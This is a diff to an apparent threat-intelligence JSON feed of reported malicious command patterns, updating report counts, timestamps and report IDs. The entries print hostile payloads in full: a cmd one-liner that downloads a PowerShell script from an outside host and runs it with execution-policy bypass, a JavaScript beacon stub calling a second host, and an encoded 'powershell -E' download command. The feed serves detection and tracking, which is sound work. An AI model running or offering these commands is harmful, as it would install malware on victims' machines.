@@ -413,9 +413,9 @@
   {
     "Pattern": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"<URL>\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1",
     "DistinctPayloadCount": 1,
-    "ReportCount": 22,
+    "ReportCount": 23,
     "FirstSeen": "2026-12-15T02:46:17.500000+00:00",
-    "LastSeen": "2026-12-17T09:53:05.081000+00:00",
+    "LastSeen": "2026-12-17T23:05:44.108000+00:00",
     "ReportIds": [
       "cmxo3o2td15fk0omll6wvwvf2",
       "cmxqzjsnk02zz0omlsr1z9hw6",
@@ -438,7 +438,8 @@
       "cmxrds4vj04qa0omlk1t0zyke",
       "cmxrdsg4604rz0omls4a632fa",
       "cmxrdskp904sj0oml7dsyz4ge",
-      "cmxrdsn3p04t10omlok1q9svh"
+      "cmxrdsn3p04t10omlok1q9svh",
+      "cmxs63zvj05gx0omlniuzbegh"
     ],
     "PayloadExamples": [
       "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1"
@@ -477,6 +478,31 @@
     ]
   },
   {
+    "Pattern": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"<URL>\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\"; (function(){var C=\"929ca6f2b370481d\",B=\"<URL>\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg.page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _rmJs(){try{var cfm=document.getElementById(\"cfm\");if(cfm)cfm.remove();}cat",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 13,
+    "FirstSeen": "2026-12-16T12:09:01.354000+00:00",
+    "LastSeen": "2026-12-17T23:06:03.040000+00:00",
+    "ReportIds": [
+      "cmxq37luo01550omlynvplhua",
+      "cmxr01ufd033f0omlecmh1mj4",
+      "cmxr02ck9034x0oml7u5vkvh6",
+      "cmxr034wo036l0omlh1m8cs25",
+      "cmxrdhisl03zk0oml4s6pxre0",
+      "cmxrdjl2v04bb0omlx3fkltag",
+      "cmxrdrbhl04io0omloypf56dy",
+      "cmxrdrck004ja0omlke2votnk",
+      "cmxrdrtvn04mo0omlxyyvj1fh",
+      "cmxrdsdm504r60oml5v17qid1",
+      "cmxs63le105g20omlpxr3xdog",
+      "cmxs6459p05hg0oml0f95slzc",
+      "cmxs64eht05ib0omlnhvnxb9f"
+    ],
+    "PayloadExamples": [
+      "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\"; (function(){var C=\"929ca6f2b370481d\",B=\"https://whatsjsme[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _rmJs(){try{var cfm=document.getElementById(\"cfm\");if(cfm)cfm.remove();}cat"
+    ]
+  },
+  {
     "Pattern": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
     "DistinctPayloadCount": 1,
     "ReportCount": 11,
@@ -497,28 +523,6 @@
     ],
     "PayloadExamples": [
       "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42"
-    ]
-  },
-  {
-    "Pattern": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"<URL>\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\"; (function(){var C=\"929ca6f2b370481d\",B=\"<URL>\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg.page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _rmJs(){try{var cfm=document.getElementById(\"cfm\");if(cfm)cfm.remove();}cat",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 10,
-    "FirstSeen": "2026-12-16T12:09:01.354000+00:00",
-    "LastSeen": "2026-12-17T09:52:52.790000+00:00",
-    "ReportIds": [
-      "cmxq37luo01550omlynvplhua",
-      "cmxr01ufd033f0omlecmh1mj4",
-      "cmxr02ck9034x0oml7u5vkvh6",
-      "cmxr034wo036l0omlh1m8cs25",
-      "cmxrdhisl03zk0oml4s6pxre0",
-      "cmxrdjl2v04bb0omlx3fkltag",
-      "cmxrdrbhl04io0omloypf56dy",
-      "cmxrdrck004ja0omlke2votnk",
-      "cmxrdrtvn04mo0omlxyyvj1fh",
-      "cmxrdsdm504r60oml5v17qid1"
-    ],
-    "PayloadExamples": [
-      "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\"; (function(){var C=\"929ca6f2b370481d\",B=\"https://whatsjsme[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _rmJs(){try{var cfm=document.getElementById(\"cfm\");if(cfm)cfm.remove();}cat"
     ]
   },
   {
